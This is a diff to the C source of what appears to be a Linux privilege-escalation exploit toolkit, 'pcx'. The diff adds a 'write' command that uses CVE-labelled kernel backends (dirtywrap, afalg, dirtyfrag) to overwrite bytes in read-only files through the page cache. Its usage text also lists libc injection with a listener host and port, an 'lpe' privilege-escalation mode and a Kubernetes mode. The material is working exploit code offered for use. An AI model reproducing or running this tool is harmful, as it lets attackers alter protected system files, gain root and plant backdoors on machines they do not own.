@@ -1,0 +1,125 @@
+diff --git a/pcx.c b/pcx.c
+index 3bc41cf..466c08c 100644
+--- a/pcx.c
++++ b/pcx.c
+@@ -2324,6 +2324,102 @@ static int cmd_k8s(int argc, char **argv)
+     return run_manager(lfd, max_sess, NULL, backend_name(g_backend));
+ }
+ 
++
++static int cmd_write(int argc, char **argv)
++{
++    const char *file = NULL, *datafile = NULL, *hex = NULL, *text = NULL;
++    const char *backend_opt = "auto";
++    long long offset = 0;
++    int quiet = 0;
++    for (int i = 0; i < argc; i++) {
++        if (strcmp(argv[i], "--file") == 0 && i + 1 < argc) file = argv[++i];
++        else if (strcmp(argv[i], "--offset") == 0 && i + 1 < argc) offset = strtoll(argv[++i], NULL, 0);
++        else if (strcmp(argv[i], "--data-file") == 0 && i + 1 < argc) datafile = argv[++i];
++        else if (strcmp(argv[i], "--hex") == 0 && i + 1 < argc) hex = argv[++i];
++        else if (strcmp(argv[i], "--text") == 0 && i + 1 < argc) text = argv[++i];
++        else if (strcmp(argv[i], "--backend") == 0 && i + 1 < argc) backend_opt = argv[++i];
++        else if (strcmp(argv[i], "--quiet") == 0) quiet = 1;
++    }
++    if (!file || offset < 0) {
++        fprintf(stderr, "[-] write: --file PATH and non-negative --offset required\n");
++        return 1;
++    }
++
++    uint8_t *data = NULL;
++    size_t len = 0;
++    if (datafile) {
++        FILE *f = fopen(datafile, "rb");
++        if (!f) { fprintf(stderr, "[-] open %s: %s\n", datafile, strerror(errno)); return 1; }
++        if (fseek(f, 0, SEEK_END) != 0) { fclose(f); return 1; }
++        long sz = ftell(f);
++        if (sz < 0) { fclose(f); return 1; }
++        rewind(f);
++        data = malloc((size_t)sz + 1);
++        if (!data) { fclose(f); return 1; }
++        if (fread(data, 1, (size_t)sz, f) != (size_t)sz) {
++            fprintf(stderr, "[-] read %s failed\n", datafile);
++            free(data); fclose(f); return 1;
++        }
++        len = (size_t)sz;
++        fclose(f);
++    } else if (hex) {
++        size_t hlen = strlen(hex);
++        if (hlen == 0 || (hlen & 1)) {
++            fprintf(stderr, "[-] write: --hex must have even non-zero length\n");
++            return 1;
++        }
++        len = hlen / 2;
++        data = malloc(len);
++        if (!data) return 1;
++        for (size_t i = 0; i < len; i++) {
++            char b[3] = { hex[i * 2], hex[i * 2 + 1], 0 };
++            char *end = NULL;
++            unsigned long v = strtoul(b, &end, 16);
++            if (!end || *end != '\0') {
++                fprintf(stderr, "[-] write: invalid hex at byte %zu\n", i);
++                free(data); return 1;
++            }
++            data[i] = (uint8_t)v;
++        }
++    } else if (text) {
++        len = strlen(text);
++        data = malloc(len ? len : 1);
++        if (!data) return 1;
++        memcpy(data, text, len);
++    } else {
++        fprintf(stderr, "[-] write: one of --text/--hex/--data-file required\n");
++        return 1;
++    }
++    if (len == 0) {
++        fprintf(stderr, "[-] write: empty payload\n");
++        free(data);
++        return 1;
++    }
++
++    int fd = open(file, O_RDONLY);
++    if (fd < 0) {
++        fprintf(stderr, "[-] open %s: %s\n", file, strerror(errno));
++        free(data);
++        return 1;
++    }
++    g_backend = choose_backend(backend_opt);
++    if (!g_backend) {
++        fprintf(stderr, "[-] no usable write backend\n");
++        close(fd); free(data); return 1;
++    }
++    snprintf(g_write_path, sizeof(g_write_path), "%s", file);
++    int old_verbose = verbose;
++    verbose = !quiet;
++    fprintf(stderr, "[*] write file=%s offset=0x%llx len=%zu backend=%s%s%s [%s%s%s]\n",
++            file, (unsigned long long)offset, len, C_BOLD, backend_name(g_backend), C_RESET,
++            C_CYAN, backend_cve(g_backend), C_RESET);
++    int rc = backend_write_verify(fd, (off_t)offset, data, len, "write");
++    verbose = old_verbose;
++    close(fd);
++    free(data);
++    return rc == 0 ? 0 : 1;
++}
++
+ static void usage(void)
+ {
+     fprintf(stderr,
+@@ -2332,6 +2428,9 @@ static void usage(void)
+         "  pcx probe   [--libc PATH]\n"
+         "  pcx inject  [--libc PATH] [--backend auto|dirtywrap|afalg|dirtyfrag]\n"
+         "              [--lhost IP] [--lport PORT] [--max N] [--backup PATH] [--quiet]\n"
++        "  pcx write   --file PATH [--offset N] [--backend auto|dirtywrap|afalg|dirtyfrag]\n"
++        "              (--text STR|--hex HEX|--data-file PATH) [--quiet]\n"
++        "              generic page-cache write to a read-only file (no size change)\n"
+         "  pcx restore [--libc PATH] [--backend auto|dirtywrap|afalg|dirtyfrag] [--backup PATH] [--force]\n"
+         "              [--clean CLEAN_LIBC]   rebuild backup from a clean copy if backup was lost\n"
+         "  pcx lpe     [--target PATH] [--backend auto|dirtywrap|afalg|dirtyfrag]\n"
+@@ -2360,6 +2459,7 @@ int main(int argc, char **argv)
+     if (strcmp(argv[1], "inject") == 0) return cmd_inject(argc - 2, argv + 2);
+     if (strcmp(argv[1], "lpe") == 0) return cmd_lpe(argc - 2, argv + 2);
+     if (strcmp(argv[1], "k8s") == 0) return cmd_k8s(argc - 2, argv + 2);
++    if (strcmp(argv[1], "write") == 0) return cmd_write(argc - 2, argv + 2);
+     if (strcmp(argv[1], "restore") == 0) {
+         const char *libc_opt = NULL, *backend_opt = "auto", *clean_opt = NULL;
+         int force = 0;
